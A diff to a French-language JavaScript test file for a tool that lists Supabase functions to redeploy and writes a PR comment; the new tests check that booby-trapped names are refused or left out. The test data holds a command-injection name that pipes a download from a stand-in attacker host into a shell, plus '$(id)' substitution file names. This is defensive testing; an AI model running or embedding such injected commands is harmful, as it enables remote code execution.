@@ -68,8 +68,33 @@ test("import indirect, fichier que personne n'embarque, bloc de configuration, f
 test("commentaire de PR : reconnaissable, commande sans la fonction retirée, dit aussi quand il n'y a plus rien", () => {
   const md = enMarkdown([{ fonction: "a", etat: "retiree", fichiers: [] }, { fonction: "b", etat: "modifiee", fichiers: [{ fichier: "supabase/functions/agent/outils.js", etat: "modifié" }] }], { reference: "1", arrivee: "2" });
   assert.ok(md.startsWith(MARQUE));
-  assert.match(md, /^scripts\/deployer-gestion\.sh b$/m);
+  assert.match(md, /^scripts\/deployer-gestion\.sh 'b'$/m);
   assert.match(md, /\| `b` \| `agent\/outils\.js` \|/);
   assert.match(enMarkdown([], { reference: "1", arrivee: "2" }), /Aucune/);
   assert.equal(blocsConfig("a = 1\n[functions.x]\nb = 2 \n# c").x, "[functions.x]\nb = 2");
+});
+
+test("R433-01 : un nom de fonction ou de fichier piégé ne part jamais dans le commentaire", (t) => {
+  const { d, ecrire, commit } = depot();
+  t.after(() => fs.rmSync(d, { recursive: true, force: true }));
+  const c = commit();
+  for (const nom of ["x;curl evil.example|sh;#", "Maj", "a b", "-rf", "a\nb"]) {
+    ecrire(`supabase/functions/${nom}/index.ts`, "export {};\n");
+    assert.throws(() => aRedeployer(d, c, commit()), /nom de fonction refusé/, nom);
+    fs.rmSync(path.join(d, "supabase/functions", nom), { recursive: true });
+    commit();
+  }
+  ecrire("supabase/functions/b/index.ts", 'import "./`$(id)`|x.js";\n');
+  ecrire("supabase/functions/b/`$(id)`|x.js", "export {};\n");
+  const md = enMarkdown(aRedeployer(d, c, commit()), { reference: "1", arrivee: "2" });
+  assert.doesNotMatch(md, /\$\(id\)/);
+  assert.match(md, /nom de fichier inhabituel/);
+  assert.throws(() => enMarkdown([{ fonction: "x;y", etat: "nouvelle", fichiers: [] }], { reference: "1", arrivee: "2" }), /refusé/);
+});
+
+test("R433-08 : le graphe d'imports voit tout ce qu'une fonction embarque (aucun import calculé, aucun fichier lu)", () => {
+  const dossier = path.join(RACINE, "supabase/functions");
+  const tous = (x) => fs.readdirSync(x, { withFileTypes: true }).flatMap((e) => (e.isDirectory() ? tous(path.join(x, e.name)) : /\.(ts|js|mjs)$/.test(e.name) ? [path.join(x, e.name)] : []));
+  const fautes = tous(dossier).flatMap((f) => [...fs.readFileSync(f, "utf8").replace(/^\s*\/\/.*$/gm, "").matchAll(/\bimport\s*\(\s*(?!["'][^"']+["']\s*\))|\bDeno\.(?:readTextFile|readFile|open)(?:Sync)?\b|\bimport\.meta\.resolve\b/g)].map((m) => `${path.relative(RACINE, f)} : ${m[0]}`));
+  assert.deepEqual(fautes, []);
 });
